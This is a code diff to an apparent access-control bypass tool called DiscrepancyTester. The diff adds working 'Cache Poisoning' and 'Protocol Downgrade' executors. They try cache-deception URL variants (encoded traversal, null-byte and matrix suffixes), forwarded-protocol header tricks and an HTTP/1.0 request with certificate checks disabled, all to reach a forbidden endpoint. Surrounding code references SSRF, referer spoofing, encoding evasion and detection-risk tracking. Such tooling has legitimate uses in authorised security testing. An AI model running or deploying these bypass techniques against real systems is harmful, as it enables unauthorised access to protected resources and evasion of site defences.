@@ -6420,6 +6420,8 @@ class DiscrepancyTester:
             'Encoding Evasion': self._execute_encoding_evasion,
             'Referer/Origin Spoofing': self._execute_referer_spoofing,
             'SSRF Exploitation': self._execute_ssrf,
+            'Cache Poisoning': self._execute_cache_poisoning,
+            'Protocol Downgrade': self._execute_protocol_downgrade,
         }
 
         print(f"\n     📊 Optimal Attack Plan Generated:")
@@ -6543,9 +6545,9 @@ class DiscrepancyTester:
                     execution_feedback[technique_id] = {'success': False, 'error': str(e)}
                     print(f"    [✗] {technique_name}: Error — {str(e)}")
             else:
-                # Node has no executor: it is an informational/planning-only step
-                # (e.g. Cache Poisoning, Protocol Downgrade are modelled in the
-                # graph but not yet implemented as executors).
+                # Safety net: a graph node with no executor is treated as an
+                # informational/planning-only step. All current attack techniques
+                # have executors; this only fires if a new node is added later.
                 # Reported clearly instead of a cryptic "skipped"; adaptive
                 # replanning still updates its probability from the lack of data.
                 print(f"    [~] {technique_name}: informational step — no executor implemented yet, not run")
@@ -6570,6 +6572,108 @@ class DiscrepancyTester:
                       f" → {adapted_details['success_probability']:.2%}")
                 print(f"        Det. risk : {details['detection_risk']:.2%}"
                       f" → {adapted_details['detection_risk']:.2%}")
+
+    @staticmethod
+    def _cache_deception_urls(forbidden_url: str) -> List[str]:
+        """Cache-deception path variants: trick a caching layer into serving or
+        caching the protected resource as if it were a static file."""
+        base = (forbidden_url or '').rstrip('/')
+        variants = []
+        for ext in ('.css', '.js', '.png', '.ico'):
+            variants.append(f"{base}/nonexistent{ext}")   # path confusion
+            variants.append(f"{base}%2f%2e%2e%2fx{ext}")  # traversal-ish suffix
+            variants.append(f"{base};x{ext}")             # matrix parameter
+            variants.append(f"{base}%00x{ext}")           # null-byte suffix
+        variants.append(f"{base}/..%2f")                  # normalization
+        return variants
+
+    def _execute_cache_poisoning(self) -> Dict:
+        """Attempt cache deception against the forbidden endpoint; success if a
+        variant returns a non-blocked, non-404 status (the cache served it)."""
+        attempts = 0
+        for url in self._cache_deception_urls(self.forbidden_endpoint):
+            attempts += 1
+            try:
+                self.rate_limiter.wait()
+                r = self.session.get(url, timeout=5)
+                if r.status_code not in [401, 403, 404, 429]:
+                    return {'success': True, 'status_code': r.status_code,
+                            'method': 'cache_deception', 'url': url}
+            except Exception:
+                continue
+        return {'success': False, 'status_code': 403, 'attempts': attempts,
+                'message': 'All cache-poisoning attempts failed'}
+
+    @staticmethod
+    def _protocol_downgrade_probes(forbidden_url: str) -> List[Dict]:
+        """Scheme- and header-based protocol-confusion probes (HTTP/1.0 is tried
+        separately in the executor)."""
+        pu = urlparse(forbidden_url)
+        other = 'http' if pu.scheme == 'https' else 'https'
+        probes: List[Dict] = [
+            {'url': pu._replace(scheme=other).geturl(), 'headers': {}, 'label': f'scheme:{other}'},
+        ]
+        for hs in (
+            {'X-Forwarded-Proto': 'http'},
+            {'X-Forwarded-Scheme': 'http'},
+            {'X-Forwarded-SSL': 'off'},
+            {'X-Forwarded-Port': '80'},
+            {'Upgrade-Insecure-Requests': '0', 'Connection': 'close'},
+        ):
+            probes.append({'url': forbidden_url, 'headers': hs,
+                           'label': 'header:' + ','.join(hs)})
+        return probes
+
+    @staticmethod
+    def _try_http10(url: str) -> Optional[int]:
+        """Best-effort HTTP/1.0 GET (stdlib only); returns the status code."""
+        import http.client
+        import ssl
+        pu = urlparse(url)
+        host = pu.hostname
+        port = pu.port or (443 if pu.scheme == 'https' else 80)
+        path = pu.path or '/'
+        if pu.query:
+            path += '?' + pu.query
+        if pu.scheme == 'https':
+            conn = http.client.HTTPSConnection(
+                host, port, timeout=5, context=ssl._create_unverified_context())
+        else:
+            conn = http.client.HTTPConnection(host, port, timeout=5)
+        conn._http_vsn = 10
+        conn._http_vsn_str = 'HTTP/1.0'
+        try:
+            conn.request('GET', path, headers={'Host': host})
+            return conn.getresponse().status
+        finally:
+            conn.close()
+
+    def _execute_protocol_downgrade(self) -> Dict:
+        """Attempt protocol downgrade/confusion against the forbidden endpoint."""
+        attempts = 0
+        for probe in self._protocol_downgrade_probes(self.forbidden_endpoint):
+            attempts += 1
+            try:
+                self.rate_limiter.wait()
+                r = self.session.get(probe['url'], headers=probe['headers'], timeout=5)
+                if r.status_code not in [401, 403, 429]:
+                    return {'success': True, 'status_code': r.status_code,
+                            'method': 'protocol_downgrade', 'variant': probe['label'],
+                            'headers_used': probe['headers'], 'url': probe['url']}
+            except Exception:
+                continue
+        # HTTP/1.0 downgrade (best-effort)
+        try:
+            self.rate_limiter.wait()
+            code = self._try_http10(self.forbidden_endpoint)
+            attempts += 1
+            if code is not None and code not in [401, 403, 429]:
+                return {'success': True, 'status_code': code,
+                        'method': 'http10_downgrade', 'url': self.forbidden_endpoint}
+        except Exception:
+            pass
+        return {'success': False, 'status_code': 403, 'attempts': attempts,
+                'message': 'All protocol-downgrade attempts failed'}
 
     # Seconds to wait for an OOB callback after sending SSRF payloads.
     SSRF_OOB_WAIT = 6.0
